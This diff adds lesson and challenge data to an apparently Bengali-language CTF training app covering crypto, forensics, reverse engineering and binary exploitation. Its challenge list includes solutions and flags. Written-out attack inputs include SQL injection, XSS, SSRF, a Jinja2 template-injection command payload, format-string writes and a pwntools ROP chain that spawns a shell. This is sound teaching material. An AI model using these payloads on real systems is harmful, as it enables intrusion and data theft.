+      { hd:"Hash Types চেনো", cl:"c", body:`<div class="cb"><pre><span class="m"># MD5 = 32 hex chars</span>
+<span class="y">5f4dcc3b5aa765d61d8327deb882cf99</span>   <span class="g">← "password"</span>
+
+<span class="m"># SHA1 = 40 hex chars</span>
+<span class="y">5baa61e4c9b93f3f0682250b6cf8331b7ee68fd8</span>
+
+<span class="m"># SHA256 = 64 hex chars</span>
+<span class="y">5e884898da28047151d0e56f8dc6292773603d0d...</span>
+
+<span class="m"># Python-এ hash করো:</span>
+<span class="c">import</span> hashlib
+hashlib.md5(<span class="y">b"hello"</span>).hexdigest()
+hashlib.sha256(<span class="y">b"hello"</span>).hexdigest()</pre></div>` },
+      { hd:"Hash Crack করো", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt">Hash-এর length দেখো → type বোঝো (32=MD5, 40=SHA1, 64=SHA256)</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt"><b>crackstation.net</b> এ paste করো — সাথে সাথে common password দেখাবে</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">না পেলে: hashcat বা john the ripper</div></div>
+</div>
+<div class="tip"><b>💡 CTF TIP</b>"flag123", "password", "admin", "ctf" এর hash প্রায়ই দেওয়া থাকে — crackstation.net-এ দিলেই পাবে!</div>` }
+    ],
+    quiz:{ q:"MD5 hash কত character?", opts:["16","32","40","64"], ans:1 }
+  },
+  { id:"c3", title:"RSA Basics & Attacks", level:"intermediate", icon:"🔐",
+    steps:[
+      { hd:"RSA কীভাবে কাজ করে", cl:"g", body:`RSA = public key ও private key। Public key দিয়ে encrypt, private key দিয়ে decrypt।
+
+<b>Key generation:</b> দুটো বড় prime number (p, q) বেছে n=p×q বানানো হয়।` },
+      { hd:"RSA Math", cl:"c", body:`<div class="cb"><pre><span class="m"># Key generation steps:</span>
+p = <span class="y">61</span>,  q = <span class="y">53</span>         <span class="m"># দুটো prime</span>
+n = p × q = <span class="g">3233</span>        <span class="m"># modulus</span>
+φ(n) = (p-1)(q-1) = <span class="g">3120</span>
+e = <span class="y">17</span>                   <span class="m"># public exponent</span>
+d = <span class="y">2753</span>                 <span class="m"># private exponent</span>
+
+<span class="m"># Encrypt: c = m^e mod n</span>
+<span class="m"># Decrypt: m = c^d mod n</span>
+
+<span class="m"># Python RSA crack (small n):</span>
+<span class="c">from</span> sympy <span class="c">import</span> factorint
+factors = factorint(n)   <span class="m"># p ও q বের করো</span></pre></div>` },
+      { hd:"CTF RSA Attacks", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt"><b>Small n:</b> n factorize করো → p,q পাবে → private key বের করো</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt"><b>e=1:</b> c=m^1 mod n → m=c সরাসরি</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt"><b>Same n, different e:</b> Common modulus attack</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt"><b>Tool:</b> RsaCtfTool — <code>python3 RsaCtfTool.py --publickey key.pub --decrypt cipher</code></div></div>
+</div>` }
+    ],
+    quiz:{ q:"RSA-তে n কীভাবে তৈরি হয়?", opts:["e+d","p×q","p^e","random number"], ans:1 }
+  },
+  { id:"c4", title:"AES & Modern Crypto Attacks", level:"advanced", icon:"🔐",
+    steps:[
+      { hd:"AES কীভাবে কাজ করে", cl:"g", body:`AES = Advanced Encryption Standard। Symmetric cipher — একই key দিয়ে encrypt ও decrypt।
+
+<b>Modes:</b> ECB, CBC, CTR, GCM। CTF-এ সবচেয়ে বেশি ECB ও CBC আসে।` },
+      { hd:"ECB Mode Weakness", cl:"c", body:`<div class="cb"><pre><span class="m"># ECB: প্রতিটা block আলাদাভাবে encrypt হয়</span>
+<span class="m"># একই plaintext block → একই ciphertext block!</span>
+
+Block 1: <span class="y">AAAAAAAAAAAAAAAA</span> → <span class="r">X1X1X1X1X1X1X1X1</span>
+Block 2: <span class="y">AAAAAAAAAAAAAAAA</span> → <span class="r">X1X1X1X1X1X1X1X1</span>  <span class="g">← same!</span>
+Block 3: <span class="y">BBBBBBBBBBBBBBBB</span> → <span class="r">Y2Y2Y2Y2Y2Y2Y2Y2</span>
+
+<span class="m"># ECB Penguin attack — pattern দেখা যায়!</span>
+<span class="m"># CTF: chosen-plaintext দিয়ে oracle query করো</span></pre></div>` },
+      { hd:"CBC Padding Oracle", cl:"r", body:`<div class="cb"><pre><span class="m"># CBC: প্রতিটা block আগেরটার সাথে XOR হয়</span>
+<span class="m"># Padding Oracle: server error দেখে plaintext বের করা</span>
+
+<span class="m"># যদি server "padding error" বলে →</span>
+<span class="m"># bit-by-bit plaintext recover করা যায়!</span>
+
+<span class="m"># Tool:</span>
+$ python3 paddingoracle.py \
+  --url <span class="y">http://target/decrypt</span> \
+  --ciphertext <span class="y">DEADBEEF...</span></pre></div>
+<div class="tip"><b>💡 CTF TIP</b>AES CTF challenge-এ সবার আগে দেখো: ECB mode? CBC? IV দেওয়া আছে? n কী?</div>` }
+    ],
+    quiz:{ q:"AES ECB mode-এর দুর্বলতা কী?", opts:["খুব ধীর","একই plaintext → একই ciphertext","Key ছোট","IV নেই"], ans:1 }
+  }
+]},
+
+// ─────────────────── FORENSICS ───────────────────
+forensics: { name:"Digital Forensics", lessons:[
+  { id:"f1", title:"Steganography", level:"foundation", icon:"🔍",
+    steps:[
+      { hd:"Steganography কী?", cl:"g", body:`ফাইলের ভেতরে (সাধারণত ছবি বা audio) তথ্য লুকানো। বাইরে থেকে normal মনে হয়।
+
+CTF-এ সবচেয়ে বেশি দেখা যায় — প্রায়ই ছবির মধ্যে flag!` },
+      { hd:"Step-by-Step Workflow", cl:"c", body:`<div class="cb"><pre><span class="m"># Step 1: File type চেক</span>
+$ file image.jpg
+<span class="g">image.jpg: PNG image data</span>  <span class="r">← সন্দেহজনক!</span>
+
+<span class="m"># Step 2: Readable text খোঁজো</span>
+$ strings image.jpg
+$ strings image.jpg | grep -i flag
+
+<span class="m"># Step 3: Metadata</span>
+$ exiftool image.jpg
+
+<span class="m"># Step 4: Hidden files</span>
+$ binwalk image.jpg
+$ binwalk -e image.jpg    <span class="m"># extract করো</span>
+
+<span class="m"># Step 5: steghide</span>
+$ steghide extract -sf image.jpg
+<span class="m"># Password: "" বা "password" try করো</span>
+
+<span class="m"># Step 6: LSB stego</span>
+$ zsteg image.png
+$ stegsolve image.png     <span class="m"># GUI tool</span></pre></div>` },
+      { hd:"Online Tools", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt"><b>stegonline.georgeom.net</b> — LSB analysis</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt"><b>stylesuxxors.github.io/stego-toolkit</b> — automated</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt"><b>aperisolve.fr</b> — সব stego tool একসাথে!</div></div>
+</div>
+<div class="tip"><b>💡 CTF Workflow</b>strings → exiftool → binwalk → steghide → zsteg → aperisolve</div>` }
+    ],
+    quiz:{ q:"ছবির ভেতরে লুকানো file বের করতে?", opts:["exiftool","strings","binwalk","grep"], ans:2 }
+  },
+  { id:"f2", title:"File Magic Bytes", level:"foundation", icon:"🔍",
+    steps:[
+      { hd:"Magic Bytes কী?", cl:"g", body:`প্রতিটা ফাইলের শুরুতে fixed bytes থাকে যা তার type বলে। Extension মিথ্যা হতে পারে — magic bytes কখনো না।` },
+      { hd:"গুরুত্বপূর্ণ Magic Bytes", cl:"c", body:`<div class="cb"><pre><span class="m"># Format: type → hex → ASCII</span>
+PNG   →  <span class="y">89 50 4E 47</span>  →  .PNG
+JPG   →  <span class="y">FF D8 FF E0</span>
+PDF   →  <span class="y">25 50 44 46</span>  →  %PDF
+ZIP   →  <span class="y">50 4B 03 04</span>  →  PK..
+ELF   →  <span class="y">7F 45 4C 46</span>  →  .ELF
+GIF   →  <span class="y">47 49 46 38</span>  →  GIF8
+MP3   →  <span class="y">49 44 33</span>     →  ID3
+7ZIP  →  <span class="y">37 7A BC AF</span>  →  7z..
+
+<span class="m"># Check করো:</span>
+$ file suspicious.jpg
+$ xxd suspicious.jpg | head -3</pre></div>` },
+      { hd:"Practical Attack", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt"><code>file image.jpg</code> — আসল type কী?</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt"><code>xxd image.jpg | head</code> — প্রথম bytes দেখো</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">PK থাকলে → rename করো .zip → extract করো!</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt">Extracted folder-এ flag.txt খোঁজো</div></div>
+</div>
+<div class="tip"><b>💡 CTF TRICK</b>.jpg দেওয়া কিন্তু আসলে ZIP ফাইল — এই trick খুব common!</div>` }
+    ],
+    quiz:{ q:"ZIP file-এর magic bytes?", opts:["FF D8 FF","89 50 4E 47","50 4B 03 04","7F 45 4C 46"], ans:2 }
+  },
+  { id:"f3", title:"Memory & Network Forensics", level:"intermediate", icon:"🔍",
+    steps:[
+      { hd:"Memory Forensics", cl:"g", body:`RAM dump থেকে password, process, network connection বের করা।
+
+<b>Tool: Volatility</b> — সবচেয়ে popular memory forensics framework।` },
+      { hd:"Volatility Commands", cl:"c", body:`<div class="cb"><pre><span class="m"># Profile detect করো:</span>
+$ vol.py -f memory.dmp imageinfo
+
+<span class="m"># Running processes:</span>
+$ vol.py -f mem.dmp --profile=Win7SP1x64 pslist
+$ vol.py -f mem.dmp --profile=Win7SP1x64 pstree
+
+<span class="m"># Network connections:</span>
+$ vol.py -f mem.dmp --profile=Win7SP1x64 netscan
+
+<span class="m"># Passwords (hashdump):</span>
+$ vol.py -f mem.dmp --profile=Win7SP1x64 hashdump
+
+<span class="m"># Process dump করো:</span>
+$ vol.py -f mem.dmp --profile=Win7SP1x64 \
+  memdump -p 1234 --dump-dir ./out/</pre></div>` },
+      { hd:"Wireshark — Network Packet Analysis", cl:"y", body:`<div class="cb"><pre><span class="m"># .pcap file দেওয়া থাকে CTF-এ</span>
+<span class="m"># Wireshark দিয়ে open করো</span>
+
+<span class="m"># Useful filters:</span>
+http                          <span class="m"># HTTP traffic</span>
+http.request.method == "POST" <span class="m"># POST requests</span>
+tcp.port == 80                <span class="m"># port filter</span>
+ftp                           <span class="m"># FTP (plain text!)</span>
+
+<span class="m"># Follow TCP Stream → full conversation দেখো</span>
+<span class="m"># Export Objects → HTTP → files বের করো</span></pre></div>` }
+    ],
+    quiz:{ q:"Volatility কিসের জন্য ব্যবহার হয়?", opts:["Web hacking","Memory forensics","Steganography","Password crack"], ans:1 }
+  },
+  { id:"f4", title:"Anti-Forensics & Timeline", level:"advanced", icon:"🔍",
+    steps:[
+      { hd:"Anti-Forensics কী?", cl:"r", body:`Attacker যখন তার কার্যক্রমের চিহ্ন মুছে ফেলার চেষ্টা করে — timestamp manipulation, log deletion, encryption।` },
+      { hd:"Timeline Reconstruction", cl:"c", body:`<div class="cb"><pre><span class="m"># Linux: file timestamps</span>
+$ stat file.txt
+<span class="m">Access: 2024-01-15 10:30:22</span>
+<span class="m">Modify: 2024-01-15 10:29:11</span>
+<span class="m">Change: 2024-01-15 10:29:11</span>
+
+<span class="m"># Log files খোঁজো:</span>
+/var/log/auth.log   <span class="m"># login attempts</span>
+/var/log/syslog     <span class="m"># system events</span>
+~/.bash_history     <span class="m"># command history</span>
+
+<span class="m"># Deleted files recover:</span>
+$ testdisk disk.img
+$ photorec disk.img</pre></div>` },
+      { hd:"Malware Artifacts", cl:"y", body:`<div class="cb"><pre><span class="m"># Windows Registry (malware persistence):</span>
+HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+HKLM\Software\Microsoft\Windows\CurrentVersion\Run
+
+<span class="m"># Prefetch files — কোন program চলেছিল:</span>
+C:\Windows\Prefetch\
+
+<span class="m"># Event logs:</span>
+C:\Windows\System32\winevt\Logs\
+
+<span class="m"># Tool: Autopsy (GUI forensics suite)</span>
+<span class="m"># Tool: FTK Imager</span></pre></div>` }
+    ],
+    quiz:{ q:"Deleted file recover করতে কোন tool?", opts:["Wireshark","Volatility","testdisk/photorec","exiftool"], ans:2 }
+  }
+]},
+
+// ─────────────────── REVERSE ENGINEERING ───────────────────
+re: { name:"Reverse Engineering", lessons:[
+  { id:"r1", title:"RE First Steps", level:"foundation", icon:"⚙️",
+    steps:[
+      { hd:"Reverse Engineering কী?", cl:"g", body:`Compiled binary (machine code) বিশ্লেষণ করে বোঝা কী করে — source code ছাড়াই।
+
+CTF-এ: একটা program দেওয়া হয়, তোমাকে secret/flag বের করতে হবে।` },
+      { hd:"Quick Win — strings", cl:"c", body:`<div class="cb"><pre><span class="m"># প্রথমেই strings — অনেক সময় flag সরাসরি পাও!</span>
+$ strings ./crackme
+...
+<span class="y">Enter password: </span>
+<span class="g">flag{h3ll0_w0rld}</span>     <span class="r">← এভাবে পেতে পারো!</span>
+<span class="y">Wrong password!</span>
+
+<span class="m"># grep দিয়ে filter:</span>
+$ strings ./crackme | grep -i flag
+$ strings ./crackme | grep -i pass
+$ strings ./crackme | grep CTF
+
+<span class="m"># ltrace — library calls দেখো:</span>
+$ ltrace ./crackme
+<span class="g">strcmp("myinput", "s3cr3t_p4ss")</span>  <span class="r">← password পেয়ে গেলে!</span></pre></div>` },
+      { hd:"Ghidra দিয়ে Decompile", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt"><b>ghidra.re</b> থেকে ফ্রি download করো</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt">File → New Project → Import binary</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">Auto-analyze করতে দাও (Yes, All defaults)</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt">Symbol Tree → Functions → main() খোঁজো</div></div>
+<div class="step-row"><div class="step-n">5</div><div class="step-txt">Decompiled C code পড়ো — অনেক সহজ!</div></div>
+</div>
+<div class="tip"><b>💡 CTF Order</b>strings → ltrace → strace → Ghidra → GDB</div>` }
+    ],
+    quiz:{ q:"RE-তে সবার আগে কী করবে?", opts:["GDB দিয়ে debug","strings দিয়ে text খোঁজো","Assembly পড়ো","Ghidra খোলো"], ans:1 }
+  },
+  { id:"r2", title:"Assembly Basics", level:"intermediate", icon:"⚙️",
+    steps:[
+      { hd:"x86/x64 Assembly", cl:"g", body:`Assembly হলো CPU-এর language। Ghidra বা IDA-তে যা দেখবে তা Assembly (বা decompiled C)।` },
+      { hd:"গুরুত্বপূর্ণ Instructions", cl:"c", body:`<div class="cb"><pre><span class="m">; Data movement:</span>
+<span class="c">mov</span>  eax, 5       <span class="m">; eax = 5</span>
+<span class="c">mov</span>  eax, ebx     <span class="m">; eax = ebx</span>
+<span class="c">push</span> eax          <span class="m">; stack-এ রাখো</span>
+<span class="c">pop</span>  ebx          <span class="m">; stack থেকে নাও</span>
+
+<span class="m">; Arithmetic:</span>
+<span class="c">add</span>  eax, 10      <span class="m">; eax = eax + 10</span>
+<span class="c">sub</span>  eax, 5       <span class="m">; eax = eax - 5</span>
+<span class="c">xor</span>  eax, eax     <span class="m">; eax = 0 (clear)</span>
+
+<span class="m">; Comparison & Jump:</span>
+<span class="c">cmp</span>  eax, 0       <span class="m">; compare করো</span>
+<span class="c">je</span>   label        <span class="m">; equal হলে jump</span>
+<span class="c">jne</span>  label        <span class="m">; not equal হলে</span>
+<span class="c">jl</span>   label        <span class="m">; less than হলে</span>
+<span class="c">call</span> func         <span class="m">; function call</span>
+<span class="c">ret</span>               <span class="m">; function return</span></pre></div>` },
+      { hd:"Dynamic Analysis — GDB", cl:"y", body:`<div class="cb"><pre><span class="m"># GDB দিয়ে debug:</span>
+$ gdb ./crackme
+
+<span class="m"># Breakpoint দাও:</span>
+(gdb) break main
+(gdb) break *0x08048576    <span class="m"># address-এ break</span>
+
+<span class="m"># Run করো:</span>
+(gdb) run
+(gdb) run "mypassword"
+
+<span class="m"># Register দেখো:</span>
+(gdb) info registers
+(gdb) print $eax
+
+<span class="m"># Memory দেখো:</span>
+(gdb) x/20x $esp          <span class="m"># stack দেখো</span>
+(gdb) x/s 0x08048700      <span class="m"># string দেখো</span>
+
+<span class="m"># Next step:</span>
+(gdb) next    <span class="m"># বা 'n'</span>
+(gdb) step    <span class="m"># বা 's' (function-এ ঢোকে)</span></pre></div>` }
+    ],
+    quiz:{ q:"Assembly-তে 'mov eax, 5' মানে কী?", opts:["eax থেকে 5 বাদ দাও","eax = 5","5 কে stack-এ রাখো","eax compare 5"], ans:1 }
+  },
+  { id:"r3", title:"Anti-Debugging & Obfuscation", level:"advanced", icon:"⚙️",
+    steps:[
+      { hd:"Anti-Debugging কী?", cl:"r", body:`Malware বা challenge program যখন debugger চালু আছে কিনা detect করে এবং behavior বদলায়।` },
+      { hd:"Common Techniques", cl:"c", body:`<div class="cb"><pre><span class="m">; IsDebuggerPresent check:</span>
+<span class="c">call</span> IsDebuggerPresent
+<span class="c">test</span> eax, eax
+<span class="c">jnz</span>  debugger_detected    <span class="m">; bypass: NOP করো</span>
+
+<span class="m">; Timing check:</span>
+<span class="c">rdtsc</span>                      <span class="m">; timestamp counter</span>
+<span class="m">; দুটো rdtsc-এর মধ্যে বেশি সময় → debugger!</span>
+
+<span class="m"># Bypass করো:</span>
+<span class="m"># 1. Patch করো: jnz → jz অথবা NOP NOP</span>
+<span class="m"># 2. ScyllaHide plugin (OllyDbg/x64dbg)</span>
+<span class="m"># 3. GDB: set $eax = 0 (return value patch)</span></pre></div>` },
+      { hd:"Bytecode RE (Java/.NET)", cl:"y", body:`<div class="cb"><pre><span class="m"># Java .jar decompile:</span>
+$ jadx-gui app.jar      <span class="m"># GUI decompiler</span>
+$ javap -c MyClass.class <span class="m"># bytecode দেখো</span>
+
+<span class="m"># .NET decompile:</span>
+$ ilspycmd app.exe      <span class="m"># CLI decompiler</span>
+<span class="m"># dotPeek বা dnSpy (GUI)</span>
+
+<span class="m"># Python .pyc decompile:</span>
+$ decompile3 app.pyc    <span class="m"># pycdc tool</span>
+$ uncompyle6 app.pyc</pre></div>
+<div class="tip"><b>💡 TIP</b>.jar ফাইল আসলে ZIP — rename করো .zip → class files বের করো → jadx দিয়ে decompile।</div>` }
+    ],
+    quiz:{ q:"Anti-debugging bypass করতে কী করো?", opts:["strings দাও","jnz instruction NOP করো","ltrace দাও","base64 decode করো"], ans:1 }
+  }
+]},
+
+// ─────────────────── BINARY EXPLOITATION ───────────────────
+binary: { name:"Binary Exploitation", lessons:[
+  { id:"b1", title:"Buffer Overflow Basics", level:"foundation", icon:"💻",
+    steps:[
+      { hd:"Buffer Overflow কী?", cl:"g", body:`Program input-এর size check না করলে বেশি input দিয়ে পাশের memory overwrite করা যায়।
+
+<b>উদাহরণ:</b> ১০ লিটারের বালতিতে ১০০ লিটার পানি ঢাললে উপচে পড়ে — এটাই Overflow!` },
+      { hd:"Vulnerable Code & Attack", cl:"c", body:`<div class="cb"><pre><span class="m">// C code (vulnerable):</span>
+<span class="c">void</span> vuln() {
+  <span class="c">char</span> buf[<span class="y">32</span>];     <span class="m">// শুধু 32 byte</span>
+  <span class="r">gets</span>(buf);        <span class="m">// NO size check!</span>
+}
+
+<span class="m">// Attack: অনেক byte দাও</span>
+$ python3 -c <span class="y">"print('A'*100)"</span> | ./vuln
+<span class="r">Segmentation fault</span>   <span class="m">← overflow!</span>
+
+<span class="m">// Offset খোঁজো (cyclic pattern):</span>
+$ python3 -c <span class="y">"
+from pwn import *
+print(cyclic(100))
+"</span> | ./vuln</pre></div>` },
+      { hd:"Exploit Steps", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt">অনেক 'A' দাও → Segfault = vulnerable</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt">Cyclic pattern দিয়ে exact offset খোঁজো</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">Return address কোথায় overwrite হচ্ছে?</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt">win() function-এর address দাও</div></div>
+<div class="step-row"><div class="step-n">5</div><div class="step-txt">Flag পাবে!</div></div>
+</div>
+<div class="tip"><b>💡 pwntools</b>CTF binary exploit-এর জন্য সেরা Python library: <code>pip install pwntools</code></div>` }
+    ],
+    quiz:{ q:"Buffer Overflow কেন হয়?", opts:["Slow CPU","Input size check না করা","Wrong password","Memory full"], ans:1 }
+  },
+  { id:"b2", title:"ROP Chains", level:"intermediate", icon:"💻",
+    steps:[
+      { hd:"ROP কী?", cl:"g", body:`Return-Oriented Programming — program-এর নিজের code-এর ছোট ছোট টুকরো (gadget) ব্যবহার করে arbitrary code চালানো।
+
+<b>কেন দরকার:</b> NX bit চালু থাকলে stack execute হয় না — তখন ROP।` },
+      { hd:"ROP Gadgets", cl:"c", body:`<div class="cb"><pre><span class="m"># Gadget = instruction + ret</span>
+<span class="m"># Example gadgets:</span>
+pop rdi ; ret     <span class="m">← rdi তে value রাখো</span>
+pop rsi ; ret     <span class="m">← rsi তে value রাখো</span>
+pop rdx ; ret     <span class="m">← rdx তে value রাখো</span>
+syscall           <span class="m">← system call করো</span>
+
+<span class="m"># Gadgets খুঁজতে ROPgadget:</span>
+$ ROPgadget --binary ./vuln | grep "pop rdi"
+<span class="g">0x00000000004014c3 : pop rdi ; ret</span>
+
+<span class="m"># ROP chain (execve /bin/sh):</span>
+payload  = b'A' * offset
+payload += p64(pop_rdi_ret)
+payload += p64(bin_sh_addr)
+payload += p64(system_addr)</pre></div>` },
+      { hd:"pwntools Exploit", cl:"y", body:`<div class="cb"><pre><span class="c">from</span> pwn <span class="c">import</span> *
+
+elf = ELF(<span class="y">"./vuln"</span>)
+rop = ROP(elf)
+
+<span class="m"># ROP chain automatically find করো:</span>
+rop.raw(rop.find_gadget([<span class="y">'pop rdi'</span>, <span class="y">'ret'</span>]))
+rop.raw(next(elf.search(<span class="y">b'/bin/sh'</span>)))
+rop.raw(elf.plt[<span class="y">'system'</span>])
+
+payload = b<span class="y">'A'</span> * offset + rop.chain()
+
+p = process(<span class="y">"./vuln"</span>)
+p.sendline(payload)
+p.interactive()    <span class="m"># shell পাবে!</span></pre></div>` }
+    ],
+    quiz:{ q:"ROP Gadget কী?", opts:["Shellcode","instruction + ret","Buffer overflow","Format string"], ans:1 }
+  },
+  { id:"b3", title:"Format String & Heap", level:"advanced", icon:"💻",
+    steps:[
+      { hd:"Format String Attack", cl:"r", body:`printf(user_input) — user input সরাসরি format string হিসেবে দিলে memory read/write করা যায়।` },
+      { hd:"Exploit", cl:"c", body:`<div class="cb"><pre><span class="m">// Vulnerable code:</span>
+printf(input);   <span class="m">// BAD!</span>
+printf(<span class="y">"%s"</span>, input);  <span class="m">// Good</span>
+
+<span class="m">// Memory read:</span>
+$ ./vuln
+<span class="r">%x.%x.%x.%x</span>       <span class="g">→ stack থেকে values leak!</span>
+<span class="r">%7$x</span>              <span class="g">→ 7th argument</span>
+<span class="r">%s</span>                <span class="g">→ string read</span>
+
+<span class="m">// Arbitrary write (%n):</span>
+<span class="r">%100c%7$n</span>         <span class="g">→ address-এ 100 লেখো</span>
+
+<span class="m">// pwntools fmtstr_payload:</span>
+payload = fmtstr_payload(offset, {target: value})</pre></div>` },
+      { hd:"Heap Exploitation Basics", cl:"r", body:`<div class="cb"><pre><span class="m">// Heap = dynamic memory (malloc/free)</span>
+
+<span class="m">// Use-After-Free:</span>
+ptr = malloc(32);
+free(ptr);
+ptr->data = <span class="y">"attack"</span>;  <span class="m">← UAF!</span>
+
+<span class="m">// Double Free:</span>
+free(ptr);
+free(ptr);  <span class="m">← crash বা exploit!</span>
+
+<span class="m">// Heap Overflow:</span>
+<span class="c">char</span> *a = malloc(<span class="y">8</span>);
+<span class="c">char</span> *b = malloc(<span class="y">8</span>);
+strcpy(a, <span class="y">"AAAAAAAAAAAAAAAAAAA"</span>);  <span class="m">← b overwrite!</span></pre></div>
+<div class="warn"><b>⚠️ Advanced</b>এই topics binary exploitation-এর সবচেয়ে কঠিন অংশ। Foundation ভালো না হলে এখানে আসো না।</div>` }
+    ],
+    quiz:{ q:"Format string attack-এ কোন function vulnerable?", opts:["scanf","fgets","printf(input)","malloc"], ans:2 }
+  }
+]}
+
+}; // end DATA
+
+// ══════════════════════════════════════════════════
+//  CHALLENGES
+// ══════════════════════════════════════════════════
+const CHALLENGES = [
+// WEB
+{ id:"cw1", topic:"web", name:"Login Bypass", pts:50, diff:"easy", cat:"Web",
+  desc:"SQL Injection দিয়ে admin হিসেবে login করো।",
+  scenario:`Login page:\n  Username: [    ]\n  Password: [    ]\n\nServer query: SELECT * FROM users WHERE user='INPUT' AND pass='PASS'`,
+  solution:["Username-এ দাও: ' OR 1=1--","Password যেকোনো কিছু দাও","Submit করো — admin হিসেবে ঢুকবে"],
+  hints:["Single quote ' দিয়ে error test করো","OR দিয়ে সবসময় true বানাও","-- দিয়ে বাকি query comment করো"],
+  flag:"FLAG{sql_bypass_success}"
+},
+{ id:"cw2", topic:"web", name:"Alert Box", pts:75, diff:"easy", cat:"Web",
+  desc:"Search box-এ XSS দিয়ে alert popup বের করো।",
+  scenario:`Search: [           ]\nPage shows: "আপনি খুঁজেছেন: INPUT"`,
+  solution:["Search-এ দাও: <script>alert(1)<\/script>","Block হলে: <img src=x onerror=alert(1)>","Popup আসলে flag পাবে"],
+  hints:["script tag দিয়ে শুরু করো","alert() function ব্যবহারো","onerror event handler চেষ্টা করো"],
+  flag:"FLAG{xss_alert_done}"
+},
+{ id:"cw3", topic:"web", name:"SSRF Internal", pts:150, diff:"medium", cat:"Web",
+  desc:"SSRF দিয়ে internal admin panel access করো।",
+  scenario:`Image fetcher:\n  URL: [                    ]\n\nExternal URL কাজ করে। Internal কী?`,
+  solution:["URL-এ দাও: http://127.0.0.1/admin","বা: http://localhost:8080/flag","Internal response-এ flag থাকবে"],
+  hints:["localhost বা 127.0.0.1 চেষ্টা করো","বিভিন্ন port চেষ্টা করো","file:///etc/passwd ও চেষ্টা করো"],
+  flag:"FLAG{ssrf_internal_access}"
+},
+{ id:"cw4", topic:"web", name:"Template Injection", pts:200, diff:"hard", cat:"Web",
+  desc:"SSTI দিয়ে server-এ code চালাও।",
+  scenario:`Name field:\n  Hello, [INPUT]!\n\nServer uses Jinja2 template engine.`,
+  solution:["{{7*7}} দাও — 49 দেখালে vulnerable!","{{config}} দাও — config দেখাবে","Flag: {{lipsum.__globals__.os.popen('cat flag.txt').read()}}"],
+  hints:["{{7*7}} দিয়ে template injection test করো","Jinja2 syntax ব্যবহারো","os.popen দিয়ে command চালাও"],
+  flag:"FLAG{ssti_rce_achieved}"
+},
+// CRYPTO
+{ id:"cc1", topic:"crypto", name:"Decode Me", pts:50, diff:"easy", cat:"Crypto",
+  desc:"Encoded text decode করো: SGVsbG8gQ1RGIUZsYWc=",
+  scenario:`Ciphertext:\nSGVsbG8gQ1RGIUZsYWc=\n\nDecode করলে flag পাবে।`,
+  solution:["Base64 encoding চেনো (= দিয়ে শেষ)","Terminal: echo 'SGVsbG8gQ1RGIUZsYWc=' | base64 -d","বা CyberChef → From Base64"],
+  hints:["= দিয়ে শেষ মানে?","base64 -d command","CyberChef ব্যবহার করো"],
+  flag:"FLAG{Hello CTF!Flag}"
+},
+{ id:"cc2", topic:"crypto", name:"ROT Mystery", pts:75, diff:"easy", cat:"Crypto",
+  desc:"Decode করো: SYNT{ebg_guvegl_guerre}",
+  scenario:`Ciphertext: SYNT{ebg_guvegl_guerre}\n\nROT13 decode করলে flag পাবে।`,
+  solution:["ROT13 দেখতে: SYNT → FLAG","CyberChef → ROT13 recipe","বা: codecs.decode('text','rot_13')"],
+  hints:["S→F, Y→L, N→A, T→G","ROT13 = 13 ঘর সরানো","CyberChef-এ ROT13 দাও"],
+  flag:"FLAG{rot_thirty_three}"
+},
+{ id:"cc3", topic:"crypto", name:"Hash Crack", pts:100, diff:"medium", cat:"Crypto",
+  desc:"এই hash crack করো: 5f4dcc3b5aa765d61d8327deb882cf99",
+  scenario:`MD5 Hash:\n5f4dcc3b5aa765d61d8327deb882cf99\n\nOriginal password find করো।`,
+  solution:["32 char → MD5","crackstation.net এ paste করো","Common password হবে"],
+  hints:["32 character = কোন hash?","crackstation.net ব্যবহার করো","Password টা খুবই common"],
+  flag:"password"
+},
+{ id:"cc4", topic:"crypto", name:"RSA Small N", pts:200, diff:"hard", cat:"Crypto",
+  desc:"RSA crack করো: n=3233, e=17, c=2790",
+  scenario:`RSA:\n  n = 3233\n  e = 17\n  c = 2790\n\nPlaintext m বের করো।`,
+  solution:["n = p × q, n=3233 → p=61, q=53","φ(n) = (p-1)(q-1) = 3120","d = e^-1 mod φ(n) = 2753","m = c^d mod n = pow(2790, 2753, 3233)"],
+  hints:["n factorize করো","sympy.factorint(3233)","m = pow(c, d, n)"],
+  flag:"65"
+},
+// FORENSICS
+{ id:"cf1", topic:"forensics", name:"Hidden Text", pts:75, diff:"easy", cat:"Forensics",
+  desc:"ছবির metadata-তে flag লুকানো আছে।",
+  scenario:`file: photo.jpg\n\nNormal ছবি মনে হচ্ছে কিন্তু metadata-তে flag আছে।`,
+  solution:["$ exiftool photo.jpg","Comment বা Description field দেখো","Flag সেখানে থাকবে"],
+  hints:["exiftool দিয়ে metadata দেখো","Comment field চেক করো","strings ও দিয়ে দেখতে পারো"],
+  flag:"FLAG{metadata_flag_found}"
+},
+{ id:"cf2", topic:"forensics", name:"Fake Extension", pts:100, diff:"medium", cat:"Forensics",
+  desc:"image.jpg আসলে অন্য কিছু। সঠিক type বের করে flag পাও।",
+  scenario:`file: image.jpg\n\nExtension .jpg কিন্তু magic bytes ভিন্ন।`,
